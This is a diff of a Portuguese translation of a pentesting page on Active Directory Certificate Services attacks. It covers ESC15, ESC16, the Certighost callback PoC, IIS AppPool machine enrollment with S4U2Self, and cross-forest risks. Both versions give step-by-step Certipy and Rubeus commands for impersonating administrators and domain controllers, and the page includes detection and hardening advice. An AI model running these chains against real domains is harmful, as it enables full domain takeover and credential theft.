-A [pesquisa original sobre ESC15](https://trustedsec.com/blog/ekuwu-not-just-another-ad-cs-esc) explica como as políticas de aplicação fornecidas em uma solicitação para um template V1 podem substituir o Extended Key Usage configurado em uma **CA emissora sem patch**.<sup>[[15]](#references)</sup> O candidato também precisa de um template publicado que permita inscrição e aceite as propriedades necessárias de subject/request, sem exigir aprovação ou assinatura que bloqueie a emissão. Ter apenas direitos de inscrição não comprova a possibilidade de exploração. O uso de Certificate Request Agent também pode depender de um segundo template adequado e de restrições de enrollment agent; confirme o estado dos patches da CA e o resultado da emissão antes de afirmar que esse caminho é viável.
+A [pesquisa original sobre ESC15](https://trustedsec.com/blog/ekuwu-not-just-another-ad-cs-esc) explica como as políticas de aplicativo fornecidas em uma solicitação para um modelo V1 podem substituir o Uso Estendido de Chave configurado em uma **CA emissora sem correção**.<sup>[[15]](#references)</sup> Um candidato também precisa de um modelo publicado, disponível para inscrição, que permita as propriedades de assunto/solicitação necessárias e não tenha aprovação bloqueadora nem requisito de assinatura. Os direitos de inscrição, por si só, não comprovam a exploração. O uso do Certificate Request Agent pode depender adicionalmente de um segundo modelo adequado e de restrições de agente de inscrição; confirme o estado das correções da CA e o resultado da emissão antes de alegar que esse caminho é viável.
 
-### Exploração
+### <span class="translation-source-anchor" id="abuse-7"></span>Abuso
 
-A [documentação de escalonamento de privilégios do Certipy](https://github.com/ly4k/Certipy/wiki/06-%E2%80%90-Privilege-Escalation#esc15-arbitrary-application-policy-injection-in-v1-templates-cve-2024-49019-ekuwu) contém exemplos de uso mais detalhados.<sup>[[14]](#references)</sup>
+A [documentação do Certipy sobre escalonamento de privilégios](https://github.com/ly4k/Certipy/wiki/06-%E2%80%90-Privilege-Escalation#esc15-arbitrary-application-policy-injection-in-v1-templates-cve-2024-49019-ekuwu) contém exemplos de uso mais detalhados.<sup>[[14]](#references)</sup>
 
 
-O comando `find` do Certipy pode ajudar a identificar templates V1 potencialmente vulneráveis a ESC15 caso a CA não tenha os patches aplicados.
+O comando `find` do Certipy pode ajudar a identificar modelos V1 potencialmente vulneráveis ao ESC15 caso a CA não tenha sido corrigida.
 
 ```bash
 certipy find -username cccc@aaa.htb -password aaaaaa -dc-ip 10.0.0.100
 ```
 
-#### Cenário A: Impersonação direta via Schannel
+#### <span class="translation-source-anchor" id="scenario-a-direct-impersonation-via-schannel"></span>Cenário A: Impersonação direta via Schannel
 
-**Etapa 1: Solicitar um certificado, injetando a política de aplicação "Client Authentication" e a UPN do alvo.** O atacante `attacker@corp.local` tem como alvo `administrator@corp.local` usando o template V1 "WebServer" (que permite um assunto fornecido pelo solicitante).
+**Etapa 1: Solicitar um certificado, injetando a política de aplicativo "Autenticação de Cliente" e o UPN do alvo.** O atacante `attacker@corp.local` tem como alvo `administrator@corp.local` usando o modelo V1 "WebServer" (que permite que o solicitante forneça o assunto).
 
 ```bash
 certipy req \
@@ -919,19 +919,19 @@ certipy req \
     -application-policies 'Client Authentication'
 ```
 
-- `-template 'WebServer'`: O template V1 vulnerável com "Enrollee supplies subject".
-- `-application-policies 'Client Authentication'`: Injeta o OID `1.3.6.1.5.5.7.3.2` na extensão Application Policies do CSR.
-- `-upn 'administrator@corp.local'`: Define o UPN no SAN para impersonação.
+- `-template 'WebServer'`: O modelo V1 vulnerável com a opção "O solicitante fornece o assunto".
+- `-application-policies 'Client Authentication'`: Injeta o OID `1.3.6.1.5.5.7.3.2` na extensão Application Policies da CSR.
+- `-upn 'administrator@corp.local'`: Define o UPN no SAN para a impersonação.
 
-**Step 2: Autentique-se via Schannel (LDAPS) usando o certificado obtido.**
+**Etapa 2: Autenticar via Schannel (LDAPS) usando o certificado obtido.**
 
 ```bash
 certipy auth -pfx 'administrator.pfx' -dc-ip '10.0.0.100' -ldap-shell
 ```
 
-#### Cenário B: Impersonação PKINIT/Kerberos via abuso de Enrollment Agent
+#### <span class="translation-source-anchor" id="scenario-b-pkinitkerberos-impersonation-via-enrollment-agent-abuse"></span>Cenário B: Impersonação por PKINIT/Kerberos via abuso de agente de inscrição
 
-**Etapa 1: Solicite um certificado de um template V1 (com "Enrollee supplies subject"), injetando a Application Policy "Certificate Request Agent".** Esse certificado é para que o atacante (`attacker@corp.local`) se torne um agente de inscrição. Nenhum UPN é especificado para a identidade do próprio atacante, pois o objetivo é obter a capacidade de agente.
+**Etapa 1: Solicite um certificado de um modelo V1 (com "Enrollee supplies subject"), injetando a política de aplicação "Certificate Request Agent".** Este certificado é para o invasor (`attacker@corp.local`) se tornar um agente de inscrição. Nenhum UPN é especificado para a identidade do próprio invasor aqui, pois o objetivo é obter a capacidade de agente.
 
 ```bash
 certipy req \
@@ -943,7 +943,7 @@ certipy req \
 
 - `-application-policies 'Certificate Request Agent'`: Injeta o OID `1.3.6.1.4.1.311.20.2.1`.
 
-**Etapa 2: Use o certificado "agent" para solicitar um certificado em nome de um usuário privilegiado alvo.** Esta é uma etapa semelhante ao ESC3, usando o certificado da Etapa 1 como certificado do agente.
+**Etapa 2: Use o certificado de "agente" para solicitar um certificado em nome de um usuário privilegiado alvo.** Esta etapa é semelhante a ESC3, usando como certificado de agente o certificado da Etapa 1.
 
 ```bash
 certipy req \
@@ -953,31 +953,31 @@ certipy req \
     -pfx 'attacker.pfx' -on-behalf-of 'CORP\Administrator'
 ```
 
-**Etapa 3: Autentique-se como o usuário privilegiado usando o certificado "on-behalf-of".**
+**Etapa 3: Autentique-se como o usuário privilegiado usando o certificado "em nome de".**
 
 ```bash
 certipy auth -pfx 'administrator.pfx' -dc-ip '10.0.0.100'
 ```
 
-## Extensão de segurança desabilitada na CA (globalmente)-ESC16
+## <span class="translation-source-anchor" id="security-extension-disabled-on-ca-globally-esc16"></span>Extensão de segurança desativada na CA (globalmente) — ESC16
 
-### Explicação
+### <span class="translation-source-anchor" id="explanation-17"></span>Explicação
 
-**ESC16 (elevação de privilégios por ausência da extensão szOID_NTDS_CA_SECURITY_EXT)** descreve a supressão da extensão SID **szOID_NTDS_CA_SECURITY_EXT** em toda a CA. Isso é um indicador de configuração, não uma prova de que um certificado pode autenticar como outra conta. A representação de outra identidade também exige controle dos atributos ou do mapeamento da conta relevante, um modelo de autenticação de cliente que permita inscrição e um caminho de mapeamento de certificado aceito pelo controlador de domínio ou serviço efetivamente utilizado. Um KDC corrigido no modo Full Enforcement rejeita certificados sem uma extensão SID, a menos que tenham outro mapeamento forte; o procedimento Kerberos que usa apenas UPN abaixo aplica-se a KDCs mais antigos ou em modo de compatibilidade que ainda aceitam mapeamentos fracos. Consulte as [orientações da Microsoft sobre mapeamento de certificados e aplicação](https://support.microsoft.com/en-us/servicing/os/windows-server/2022/05/kb5014754-certificate-based-authentication-changes-on-windows-domain-controllers).
+**ESC16 (elevação de privilégio devido à ausência da extensão szOID_NTDS_CA_SECURITY_EXT)** descreve a supressão da extensão SID **szOID_NTDS_CA_SECURITY_EXT** em toda a CA. Este é um indicador de configuração, não uma prova de que um certificado pode autenticar como outra conta. A personificação também exige o controle dos atributos ou do mapeamento da conta relevante, um modelo de autenticação de cliente no qual seja possível se inscrever e um caminho de mapeamento de certificado aceito pelo controlador de domínio ou serviço efetivo. Um KDC corrigido no modo de imposição total rejeita certificados sem uma extensão SID, a menos que tenham outro mapeamento forte; o procedimento Kerberos abaixo, que usa apenas UPN, aplica-se a KDCs mais antigos ou no modo de compatibilidade que ainda aceitam mapeamentos fracos. Consulte as [orientações da Microsoft sobre mapeamento de certificados e imposição](https://support.microsoft.com/en-us/servicing/os/windows-server/2022/05/kb5014754-certificate-based-authentication-changes-on-windows-domain-controllers).
 
 Você também pode consultar este artigo para saber mais sobre o princípio em detalhes:https://medium.com/@muneebnawaz3849/ad-cs-esc16-misconfiguration-and-exploitation-9264e022a8c6<sup>[[16]](#references)</sup>
 
-### Abuso
+### <span class="translation-source-anchor" id="abuse-8"></span>Abuso
 
-O exemplo histórico de Kerberos que usa apenas UPN a seguir baseia-se na [documentação do ESC16 do Certipy](https://github.com/ly4k/Certipy/wiki/06-%E2%80%90-Privilege-Escalation#esc16-security-extension-disabled-on-ca-globally). Ele requer um KDC que ainda aceite o mapeamento fraco resultante; `StrongCertificateBindingEnforcement=1` não é mais uma opção de substituição compatível após a atualização de segurança do Windows de 9 de setembro de 2025.<sup>[[14]](#references)</sup>
+O exemplo histórico de Kerberos usando apenas UPN abaixo é baseado na [documentação ESC16 do Certipy](https://github.com/ly4k/Certipy/wiki/06-%E2%80%90-Privilege-Escalation#esc16-security-extension-disabled-on-ca-globally). Ele exige um KDC que ainda aceite o mapeamento fraco resultante; `StrongCertificateBindingEnforcement=1` deixou de ser uma opção de substituição compatível após a atualização de segurança do Windows de 9 de setembro de 2025.<sup>[[14]](#references)</sup>
 
-Para identificar se o ambiente dos Serviços de Certificados do Active Directory (AD CS) está vulnerável ao **ESC16**
+Para identificar se o ambiente dos Serviços de Certificados do Active Directory (AD CS) é vulnerável a **ESC16**
 
 ```bash
 certipy find -u 'attacker@corp.local' -p '' -dc-ip 10.0.0.100 -stdout -vulnerable
 ```
 
-**Etapa 1: Ler o UPN inicial da conta da vítima (Opcional - para restauração).**  
+**Etapa 1: Leia o UPN inicial da conta da vítima (opcional — para restauração).**
 
 
 ```bash
@@ -987,7 +987,7 @@ certipy account \
     read
 ```
 
-**Etapa 2: Atualize o UPN da conta vítima para o `sAMAccountName` do administrador-alvo.  
+**Etapa 2: Atualize o UPN da conta da vítima para o `sAMAccountName` do administrador alvo.**
 
 ```bash
 certipy account \
@@ -996,7 +996,7 @@ certipy account \
     -user 'victim' update
 ```
 
-**Etapa 3: (Se necessário) Obtenha as credenciais da conta da "vítima" (por exemplo, via Shadow Credentials).**
+**Etapa 3: (Se necessário) Obtenha as credenciais da conta da "vítima" (por exemplo, por meio de Shadow Credentials).**
 
 ```shell
 certipy shadow \
@@ -1005,7 +1005,7 @@ certipy shadow \
     auto
 ```
 
-**Etapa 4: Solicite um certificado como o usuário "vítima" usando um modelo de autenticação de cliente no qual a conta possa se inscrever (por exemplo, "User") na CA configurada com ESC16.** A CA omite a extensão de segurança SID do certificado emitido, mas isso, por si só, não estabelece um mapeamento de autenticação utilizável. Defina a variável de ambiente do cache de credenciais Kerberos (comando de shell):
+**Etapa 4: Solicite um certificado como usuário "vítima" usando um modelo de autenticação de cliente no qual a conta possa se inscrever (por exemplo, "User"), na CA configurada para ESC16.** A CA omite a extensão de segurança SID do certificado emitido, mas isso, por si só, não estabelece um mapeamento de autenticação utilizável. Defina a variável de ambiente do cache de credenciais Kerberos (comando do shell):
 
 ```bash
 export KRB5CCNAME=victim.ccache
@@ -1020,7 +1020,7 @@ certipy req \
     -template 'User'
 ```
 
-**Etapa 5: Reverta o UPN da conta "vítima".**
+**Etapa 5: Reverta o UPN da conta «vítima».**
 
 ```bash
 certipy account \
@@ -1029,7 +1029,7 @@ certipy account \
     -user 'victim' update
 ```
 
-**Etapa 6: Em um KDC mais antigo ou em modo de compatibilidade que aceite esse mapeamento fraco, autentique-se como o administrador-alvo.**
+**Etapa 6: Em um KDC antigo ou em modo de compatibilidade que aceite esse mapeamento fraco, autentique-se como administrador de destino.**
 
 ```bash
 certipy auth \
@@ -1037,66 +1037,66 @@ certipy auth \
     -username 'administrator' -domain 'corp.local'
 ```
 
-## Rogue LDAP/LSA chase callback identity substitution (Certighost / CVE-2026-54121)
+## <span class="translation-source-anchor" id="rogue-ldaplsa-chase-callback-identity-substitution-certighost--cve-2026-54121"></span>Substituição da identidade de callback por perseguição LDAP/LSA maliciosa (Certighost / CVE-2026-54121)
 
-### Explicação
+### <span class="translation-source-anchor" id="explanation-18"></span>Explicação
 
-**Certighost** abusa de um **caminho de enrollment chase / callback do AD CS** no qual a CA confia nos atributos de solicitação fornecidos pelo solicitante para determinar a identidade que deve ser incluída no certificado emitido. No PoC público, a solicitação criada inclui:<sup>[[1]](#references)[[2]](#references)</sup>
+**Certighost** explora um **caminho de perseguição de inscrição / callback do AD CS** no qual a CA confia nos atributos de solicitação fornecidos pelo solicitante para resolver a identidade a ser incluída no certificado emitido. Na PoC pública, a solicitação preparada inclui:<sup>[[1]](#references)[[2]](#references)</sup>
 
-- **`cdc`**: host/IP controlado pelo atacante para o qual a CA fará uma conexão
-- **`rmd`**: o **nome DNS do Domain Controller alvo** a ser impersonado
+- **`cdc`**: host/IP controlado pelo invasor com o qual a CA entrará em contato
+- **`rmd`**: o **nome DNS do Controlador de Domínio de destino** a ser personificado
 
-Se a CA seguir esse chase, ela se conectará ao atacante por **SMB/LSA (`445`)** e **LDAP (`389`)**. O atacante usa uma **conta de máquina real** (geralmente criada por meio do **ms-DS-MachineAccountQuota** padrão) para que a sessão do callback seja autenticada como um principal de domínio válido, mas os serviços rogue retornam os atributos de identidade do **DC alvo**:
+Se a CA seguir esse caminho, ela se conectará ao invasor por **SMB/LSA (`445`)** e **LDAP (`389`)**. O invasor usa uma **conta de máquina real** (geralmente criada por meio de **`ms-DS-MachineAccountQuota`**, cujo valor padrão permite isso) para que a sessão de callback se autentique como uma entidade válida do domínio, mas os serviços maliciosos retornam os atributos de identidade do **DC de destino** :
 
 - `sAMAccountName`
 - `objectSid` / SID
 - `dNSHostName`
 
-Se a CA **não vincular criptograficamente a identidade retornada ao principal autenticado no callback**, ela poderá emitir um certificado para o **Domain Controller**, embora a sessão tenha sido autenticada como a conta de máquina controlada pelo atacante. Isso torna o bug conceitualmente diferente de **Certifried**: em vez de reescrever atributos do AD, como `dNSHostName`, o atacante **substitui os dados de identidade durante a resolução do callback da CA**.<sup>[[2]](#references)</sup>
+Se a CA **não vincular criptograficamente a identidade retornada à entidade principal autenticada no callback**, ela poderá emitir um certificado para o **Controlador de Domínio** , embora a sessão tenha sido autenticada como a conta de máquina controlada pelo invasor. Isso torna o bug conceitualmente diferente do **Certifried**: em vez de reescrever atributos do AD, como `dNSHostName`, o invasor **substitui os dados de identidade durante a resolução do callback da CA**.<sup>[[2]](#references)</sup>
 
 **Pré-requisitos úteis:**
 
-- **Credenciais de domínio** de baixo privilégio
-- Capacidade de **criar ou reutilizar uma conta de computador**
-- Conectividade de rede da **CA** às **portas `389` e `445`** controladas pelo atacante
-- Caminho de solicitação da CA vulnerável / sem patch (a atualização da Microsoft de **14 de julho de 2026** adicionou **validação de DC para `cdc`** e uma **comparação do SID resolvido**)
+- **Credenciais de domínio** com poucos privilégios
+- Possibilidade de **criar ou reutilizar uma conta de computador**
+- Conectividade de rede da **CA** às **portas `389` e `445`** controladas pelo invasor
+- Caminho de solicitação da CA vulnerável / sem correção (a atualização da Microsoft de **14 de julho de 2026** adicionou **validação de DC para `cdc`** e uma **comparação de SID resolvido**)
 
-O **`.pfx`** resultante pode então ser usado para **PKINIT**, produzindo um **`.ccache`** e, no fluxo do PoC publicado, o **hash NT do DC alvo**, o que normalmente é suficiente para o **comprometimento total do domínio**.
+O **`.pfx`** resultante pode então ser usado para **PKINIT**, produzindo um **`.ccache`** e, no fluxo da PoC publicada, o **hash NT do DC de destino**, o que normalmente é suficiente para **comprometer totalmente o domínio**.
 
-### Abuso
+### <span class="translation-source-anchor" id="abuse-9"></span>Abuso
 
-O PoC público automatiza toda a cadeia:<sup>[[1]](#references)</sup>
+A PoC pública automatiza toda a cadeia:<sup>[[1]](#references)</sup>
 
-1. Criar ou reutilizar uma **conta de máquina** controlada pelo atacante.
-2. Iniciar **listeners rogue de LDAP e SMB/LSA** nas portas `389` e `445`.
-3. Enviar uma solicitação de certificado com os atributos **`cdc`** controlado pelo atacante e `rmd` do alvo.
-4. Permitir que a CA se autentique nos listeners rogue como a conta de máquina controlada, mas responder às consultas de identidade com os atributos do **DC alvo**.
-5. Receber um **certificado de DC** assinado pela CA e usá-lo para **PKINIT**.
+1. Criar ou reutilizar uma **conta de máquina** controlada pelo invasor.
+2. Iniciar **listeners LDAP e SMB/LSA maliciosos** nas portas `389` e `445`.
+3. Envie uma solicitação de certificado contendo os atributos **`cdc`** e **`rmd`** controlados pelo invasor.
+4. Faça a CA se autenticar nos listeners maliciosos como a conta de máquina controlada, mas responda às consultas de identidade com os atributos do **DC de destino** .
+5. Receba um **certificado de DC** assinado pela CA e use-o para **PKINIT**.
 
 ```bash
 sudo python3 certighost.py -d playground.local -u lowpriv -p 'Password1234' --dc-ip 192.168.1.10
 ```
 
-Flags úteis em runtime do PoC:
+Opções úteis de execução do PoC:
 
-- `--listener <ip>`: escolhe explicitamente o IP de callback anunciado em `cdc`
-- `--computer-name <NAME$>`: reutiliza uma conta de máquina existente em vez de criar uma nova
+- `--listener <ip>`: escolha explicitamente o IP de callback anunciado em `cdc`
+- `--computer-name <NAME$>`: reutilize uma conta de máquina existente em vez de criar uma nova
 
-**Notas operacionais:**
+**Observações operacionais:**
 
-- O PoC precisa de **root** porque faz bind às **portas privilegiadas** `389` e `445`.
-- A exploração bem-sucedida grava localmente um **DC `.pfx`** e um **Kerberos `.ccache`**.
-- Como o certificado é mapeado para uma **conta de Domain Controller**, as ações subsequentes podem incluir **autenticação Kerberos baseada em certificado**, **DCSync** e reutilização do **hash NT de máquina** recuperado.<sup>[[2]](#references)</sup>
+- O PoC precisa de **root** porque se vincula às **portas privilegiadas** `389` e `445`.
+- A exploração bem-sucedida grava localmente um **DC `.pfx`** e um **Kerberos `.ccache`** .
+- Como o certificado é mapeado para uma **conta de Controlador de Domínio**, as ações subsequentes podem incluir **autenticação Kerberos baseada em certificado**, **DCSync** e a reutilização do **hash NT da máquina** recuperado.<sup>[[2]](#references)</sup>
 
-## Inscrição da máquina do IIS AppPool para obter Administrator no mesmo host
+## <span class="translation-source-anchor" id="iis-apppool-machine-enrollment-to-same-host-administrator"></span>Inscrição da AppPool do IIS para Administrador no mesmo host
 
 Um pool do IIS executado como `ApplicationPoolIdentity` usa a **conta de computador** do host para acessar recursos de rede. Portanto, a execução de código como `IIS AppPool\<POOL>` continua com poucos privilégios no token local, mas pode enviar uma solicitação ao AD CS que a CA autentica como `HOST$`; essa é uma transição de identidade de saída, não uma representação de token nem uma elevação local no estilo Potato.<sup>[[19]](#references)[[20]](#references)</sup>
 
-Essa cadeia exige um host IIS associado ao domínio, uma Enterprise CA acessível por RPC, um template de autenticação de máquina publicado para o qual o computador tenha direitos de inscrição, suporte a PKINIT e conectividade com KDC/SMB. Uma identidade de pool personalizada altera o principal de saída; portanto, confirme que o pool realmente usa `ApplicationPoolIdentity` antes de presumir `HOST$`.<sup>[[19]](#references)[[20]](#references)</sup>
+Essa cadeia exige um host IIS associado ao domínio, uma CA corporativa acessível por RPC, um modelo de autenticação de máquina publicado para o qual o computador tenha direitos de inscrição, suporte a PKINIT e conectividade com KDC/SMB. Uma identidade de pool personalizada altera o principal de saída; portanto, confirme que o pool realmente usa `ApplicationPoolIdentity` antes de presumir que seja `HOST$`.<sup>[[19]](#references)[[20]](#references)</sup>
 
-### Inscrição com chave controlada pelo atacante
+### <span class="translation-source-anchor" id="attacker-controlled-key-enrollment"></span>Inscrição com chave controlada pelo invasor
 
-Gere o par de chaves e a CSR fora do servidor IIS e mantenha a chave privada. Envie **apenas a CSR** a partir do worker comprometido. O [PoC ASPX Certi-Bhai](https://github.com/incredibleindishell/Certi-Bhai/blob/main/IIS_Privilege_escalation/cert.aspx) instancia `CertificateAuthority.Request`, define `CertificateTemplate:Machine`, chama `ICertRequest::Submit` e retorna o certificado emitido. Use a string de configuração da CA `CAHOST\CA-NAME`; um template `Machine` normal cria o subject a partir do AD, portanto, não são necessários dados de subject/SAN fornecidos pelo solicitante.<sup>[[18]](#references)[[19]](#references)[[21]](#references)</sup>
+Gere o par de chaves e a CSR fora do servidor IIS e mantenha a chave privada. Envie **somente a CSR** a partir do worker comprometido. O [PoC ASPX Certi-Bhai](https://github.com/incredibleindishell/Certi-Bhai/blob/main/IIS_Privilege_escalation/cert.aspx) instancia `CertificateAuthority.Request`, define `CertificateTemplate:Machine`, chama `ICertRequest::Submit` e retorna o certificado emitido. Use a string de configuração da CA `CAHOST\CA-NAME`; um modelo `Machine` normal constrói o assunto a partir do AD, portanto não são necessários dados de assunto/SAN fornecidos pelo solicitante.<sup>[[18]](#references)[[19]](#references)[[21]](#references)</sup>
 
 Combine o certificado retornado com a **chave correspondente mantida**. `certutil -MergePFX machine_cert.cer machine_cert.pfx` só funciona quando o Windows já consegue associar o certificado a uma chave privada acessível; para arquivos PEM separados, crie explicitamente um PKCS#12:<sup>[[19]](#references)[[23]](#references)</sup>
 
@@ -1105,16 +1105,16 @@ openssl pkcs12 -export -in machine_cert.cer -inkey machine_cert.key \
   -out machine_cert.pfx -name 'HOST$'
 ```
 
-Use o PFX para PKINIT e mantenha o TGT do computador retornado em base64, em vez de injetá-lo imediatamente:<sup>[[5]](#references)[[19]](#references)</sup>
+Use o PFX para PKINIT e mantenha o TGT de computador retornado em base64, em vez de injetá-lo imediatamente:<sup>[[5]](#references)[[19]](#references)</sup>
 
 ```powershell
 Rubeus.exe asktgt /user:HOST$ /domain:DOMAIN /certificate:machine_cert.pfx `
   /password:PFX_PASSWORD /nowrap
 ```
 
-### S4U2Self mais substituição de serviço no mesmo host
+### <span class="translation-source-anchor" id="s4u2self-plus-same-host-service-substitution"></span>S4U2Self e substituição de serviço no mesmo host
 
-S4U2Self permite que um serviço obtenha um ticket **para si próprio** contendo os dados de autorização de outro usuário. Com o TGT do computador, o Rubeus pode solicitar esse ticket para um usuário privilegiado, reescrever o nome do serviço no KRB-CRED retornado para CIFS e injetá-lo. Essa é a primitiva local de “delegar para si mesmo”: não requer S4U2Proxy nem uma entrada `msDS-AllowedToDelegateTo`.<sup>[[5]](#references)[[17]](#references)[[22]](#references)</sup>
+S4U2Self permite que um serviço obtenha um tíquete **para si mesmo** contendo os dados de autorização de outro usuário. Com o TGT do computador, o Rubeus pode solicitar esse tíquete para um usuário privilegiado, reescrever o nome do serviço no KRB-CRED retornado para CIFS e injetá-lo. Esta é a primitiva local de “delegar para si mesmo”: ela não requer S4U2Proxy nem uma entrada `msDS-AllowedToDelegateTo`.<sup>[[5]](#references)[[17]](#references)[[22]](#references)</sup>
 
 ```powershell
 Rubeus.exe s4u /self /impersonateuser:Administrator `
@@ -1124,56 +1124,56 @@ klist
 dir \\HOST.DOMAIN\C$
 ```
 
-O ticket substituído só pode ser usado por serviços na **mesma conta/chave de computador** (aqui, CIFS em `HOST`). Ele não é um ticket de Administrator reutilizável em outras máquinas do domínio. Além disso, o resultado demonstrado é acesso privilegiado a SMB/sistema de arquivos como Administrator; obter um processo local `NT AUTHORITY\SYSTEM` ainda exige uma etapa separada de execução remota.<sup>[[5]](#references)[[17]](#references)[[19]](#references)</sup>
+O tíquete substituído só pode ser usado por serviços na **mesma conta/chave de computador** (aqui, CIFS em `HOST`). Ele não é um tíquete de Administrador reutilizável em outras máquinas do domínio. Além disso, o resultado demonstrado é o acesso privilegiado a SMB/sistema de arquivos como Administrador; obter um processo local `NT AUTHORITY\SYSTEM` ainda exige uma etapa separada de execução remota.<sup>[[5]](#references)[[17]](#references)[[19]](#references)</sup>
 
-### Detecção e hardening
+### <span class="translation-source-anchor" id="detection-and-hardening"></span>Detecção e reforço da segurança
 
-- Na CA, correlacione os eventos do Certification Services **4886** (solicitação recebida) e **4887** (certificado emitido) para identificar solicitações inesperadas do template `Machine` feitas por contas de servidores IIS.<sup>[[19]](#references)[[24]](#references)</sup>
-- Nos DCs, o evento **4768** inclui campos de certificado quando é usada a pré-autenticação por certificado; gere alertas para solicitações PKINIT de TGT incomuns feitas por contas de servidores web. Em seguida, analise as solicitações **4769** que envolvam uma identidade privilegiada impersonada e o mesmo host. Como o Rubeus reescreve no lado do cliente o nome do serviço KRB-CRED com `/altservice`, não exija que o nome do serviço no evento 4769 do lado do DC seja `cifs`.<sup>[[5]](#references)[[25]](#references)[[26]](#references)</sup>
-- Procure por `w3wp.exe` acessando endpoints RPC da CA, criação inesperada de arquivos ASPX, acesso a compartilhamentos administrativos autenticado com Kerberos e atividade de extração de secrets. Sempre que possível, restrinja o acesso da camada de aplicações a RPC da CA/KDC/SMB e remova permissões de inscrição de computadores ou templates de autenticação de máquinas que não sejam operacionalmente necessários.<sup>[[19]](#references)</sup>
+- Na CA, correlacione os eventos dos Serviços de Certificados **4886** (solicitação recebida) e **4887** (emitido) para identificar solicitações inesperadas de modelos `Machine` feitas por contas de servidor IIS.<sup>[[19]](#references)[[24]](#references)</sup>
+- Nos DCs, o evento **4768** inclui campos de certificado quando é usada a pré-autenticação por certificado; gere alertas para solicitações PKINIT de TGT incomuns feitas por contas de servidores Web. Em seguida, examine as solicitações **4769** que envolvam uma identidade privilegiada representada e o mesmo host. Como o Rubeus `/altservice` reescreve o nome do serviço no KRB-CRED no lado do cliente, não exija que o nome do serviço 4769 no lado do DC seja `cifs`.<sup>[[5]](#references)[[25]](#references)[[26]](#references)</sup>
+- Procure por `w3wp.exe` acessando endpoints RPC da CA, criação inesperada de arquivos ASPX, acesso a compartilhamentos administrativos autenticado por Kerberos e atividade de extração de segredos. Restrinja, sempre que possível, o acesso da camada de aplicativos à CA por RPC, ao KDC e a SMB; remova direitos de inscrição de computadores ou modelos de autenticação de máquina que não sejam operacionalmente necessários.<sup>[[19]](#references)</sup>
 
-## Como o comprometimento de florestas com certificados funciona em voz passiva
+## <span class="translation-source-anchor" id="compromising-forests-with-certificates-explained-in-passive-voice"></span>Comprometimento de florestas com certificados explicado na voz passiva
 
-### Quebra de relações de confiança entre florestas por comprometimento de CAs
+### <span class="translation-source-anchor" id="breaking-of-forest-trusts-by-compromised-cas"></span>Quebra de relações de confiança entre florestas por CAs comprometidas
 
-A configuração para **inscrição entre florestas** é relativamente simples. O **certificado da CA raiz** da floresta de recursos é **publicado nas florestas de contas** pelos administradores, e os certificados das **CAs corporativas** da floresta de recursos são **adicionados aos contêineres `NTAuthCertificates` e AIA de cada floresta de contas**. Em outras palavras, essa configuração concede à **CA da floresta de recursos controle total** sobre todas as outras florestas para as quais ela gerencia a PKI. Se essa CA for **comprometida por atacantes**, eles poderão **forjar** certificados para todos os usuários das florestas de recursos e de contas, quebrando assim o limite de segurança da floresta.<sup>[[6]](#references)</sup>
+A configuração para **inscrição entre florestas** é relativamente simples. O **certificado da CA raiz** da floresta de recursos é **publicado nas florestas de contas** pelos administradores, e os certificados da **CA corporativa** da floresta de recursos são **adicionados aos contêineres `NTAuthCertificates` e AIA em cada floresta de contas**. Para esclarecer, essa configuração concede à **CA da floresta de recursos controle completo** sobre todas as outras florestas para as quais ela gerencia a PKI. Se essa CA for **comprometida por invasores**, eles poderão **forjar** certificados para todos os usuários das florestas de recursos e de contas, rompendo assim o limite de segurança da floresta.<sup>[[6]](#references)</sup>
 
-### Privilégios de inscrição concedidos a principals externos
+### <span class="translation-source-anchor" id="enrollment-privileges-granted-to-foreign-principals"></span>Privilégios de inscrição concedidos a entidades estrangeiras
 
-Em ambientes com várias florestas, é preciso ter cautela com as CAs corporativas que **publicam templates de certificados** que concedem **direitos de inscrição e edição a Authenticated Users ou principals externos** (usuários/grupos externos à floresta à qual a CA corporativa pertence).\
-Quando há autenticação através de uma relação de confiança, o AD adiciona o **SID de Authenticated Users** ao token do usuário. Assim, se um domínio tiver uma CA corporativa com um template que **conceda direitos de inscrição a Authenticated Users**, um usuário de outra floresta poderá potencialmente **se inscrever no template**. Da mesma forma, se um template **conceder explicitamente direitos de inscrição a um principal externo**, será criada uma **relação de controle de acesso entre florestas**, permitindo que um principal de uma floresta **se inscreva em um template de outra floresta**.
+Em ambientes com várias florestas, é preciso ter cautela com CAs corporativas que **publicam modelos de certificado** que permitem a **usuários autenticados ou entidades estrangeiras** (usuários/grupos externos à floresta à qual a CA corporativa pertence) ter **direitos de inscrição e edição**.\
+Após a autenticação através de uma relação de confiança, o AD adiciona o **SID de Usuários Autenticados** ao token do usuário. Assim, se um domínio tiver uma CA corporativa com um modelo que **permite direitos de inscrição a Usuários Autenticados**, um usuário de outra floresta poderá potencialmente **se inscrever no modelo**. Da mesma forma, se um modelo **conceder explicitamente direitos de inscrição a uma entidade estrangeira**, será criada uma **relação de controle de acesso entre florestas**, permitindo que uma entidade de uma floresta **se inscreva em um modelo de outra floresta**.
 
-Ambos os cenários **aumentam a superfície de ataque** de uma floresta para outra. Um atacante pode explorar as configurações do template de certificado para obter privilégios adicionais em um domínio externo.<sup>[[6]](#references)</sup>
+Ambos os cenários levam a um **aumento da superfície de ataque** de uma floresta para outra. Um atacante poderia explorar as configurações do modelo de certificado para obter privilégios adicionais em um domínio estrangeiro.<sup>[[6]](#references)</sup>
 
 
 ## <span class="translation-source-anchor" id="references"></span>Referências
 
-- [1] [Repositório PoC de aniqfakhrul/CVE-2026-54121](https://github.com/aniqfakhrul/CVE-2026-54121)
-- [2] [H0j3n - Análise técnica do Certighost](https://gist.github.com/H0j3n/a5ef2609b5f2944ac2390a191a534c26)
+- [1] [Repositório de PoC de aniqfakhrul/CVE-2026-54121](https://github.com/aniqfakhrul/CVE-2026-54121)
+- [2] [H0j3n – análise técnica do Certighost](https://gist.github.com/H0j3n/a5ef2609b5f2944ac2390a191a534c26)
 - [3] [Certify 2.0 – Blog da SpecterOps](https://specterops.io/blog/2025/08/11/certify-2-0/)
 - [4] [GhostPack/Certify](https://github.com/GhostPack/Certify)
 - [5] [GhostPack/Rubeus](https://github.com/GhostPack/Rubeus)
-- [6] [SpecterOps – Certified Pre-Owned: Abuso dos Active Directory Certificate Services](https://specterops.io/wp-content/uploads/sites/3/2022/06/Certified_Pre-Owned.pdf)
-- [7] [Oliver Lyak – Certipy 4.0: ESC9, ESC10, GUI do BloodHound, novos métodos de autenticação e solicitação e muito mais](https://research.ifcr.dk/certipy-4-0-esc9-esc10-bloodhound-gui-new-authentication-and-request-methods-and-more-7237d88061f7)
